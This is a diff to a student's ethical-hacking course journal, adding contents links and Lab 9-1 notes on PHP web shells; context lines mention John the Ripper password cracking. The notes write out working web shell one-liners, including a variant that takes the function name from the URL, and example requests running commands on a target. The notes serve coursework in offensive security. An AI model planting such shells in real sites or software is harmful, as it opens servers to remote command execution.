@@ -13,6 +13,10 @@
    - [Introduction to Metasploit](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#introduction-to-metasploit-with-msfconsole-commands-assignment-4-1)
    - [Lab 5-1 : Metasploit with MySQL](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#lab-5-1--metasploit-with-mysql)
    - [Lab 5-2 : Metasploit with Samba](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#lab-5-2--metasploit-with-samba)
+ - [Module 8 - Linux Passwords and OWASP](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#module-8)
+   - [Lab 8-1: John the Ripper](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#lab-8-1--john-the-ripper)
+ - [Module 9 - File Inclusion and PHP Shells](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#module-9)
+   - [Lab 9-1: PHP Shell](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#lab-9-1--php-shell)
 
 # Module 1 - Passive Recon
 ## Assignment 1-2 : Passive Recon Tools
@@ -332,3 +336,29 @@ dns-blacklist:
    - `sudo john` - use the JTR tool
    - `sudo john passwordsfile` and it will start scanning
    - `sudo john --show passwordsfile` - will show all the outputs from the previous crack on the passwordsfile
+
+# Module 9
+## Lab 9-1 : PHP Shell
+ + PHP is a language that allows scripts to run, which allows system() and exec() functions. To access it through HTTPD (web browser), you will need to place all PHP files in /var/www/html directory
+ + Standard PHP scripts:
+   - `<?php echo 'Hello world!'; ?>`
+   - Semicolons are IMPORTANT; don't forget the ? and <> accordingly
+   - Creating variables: $variable='value';
+   - To send spaces, use URL encoding (`%20`). I.e. `ip%20addr`
+ + Getting values from URL
+   - To get values from URL, you will need `$_GET` to get a value
+   - Hardcode into a variable, or input directly into function
+      - `$var=$_GET['var']` --- keep the variable name and the value inside GET[] the same
+      - `...system($_GET['cmd'])...` --- pulls value for cmd directly from the URL and executes it with system
+   - $_POST: similar to GET, but it accepts values through POST method on HTTP request (in packet details)
+ + Code execution and commands
+   - `system()` = allows commands to be passed through parameters, also displays output
+      - `<?php system($_GET['cmd']); ?>`
+      - In browser: `192.179.1.1/phpscript.php?cmd=whoami` will interpret cmd as whoami, then execute it
+   - `exec()` = calls a system command, does not provide output
+      - `<?php exec('dhclient'); ?>`
+ + Example codes:
+   - Standard shell: `<?php system($_GET['cmd']); ?>`
+   - To issue system vs exec function and command input: `<?php $_GET['__GET']($_GET['___GET']); ?>
+      - Will need to issue `__GET=(system or exec)&___GET=(command)`
+   - To send pings from target (using standard shell): `192.168.1.1/cmd=ping%20-c3%20192.168.1.2`
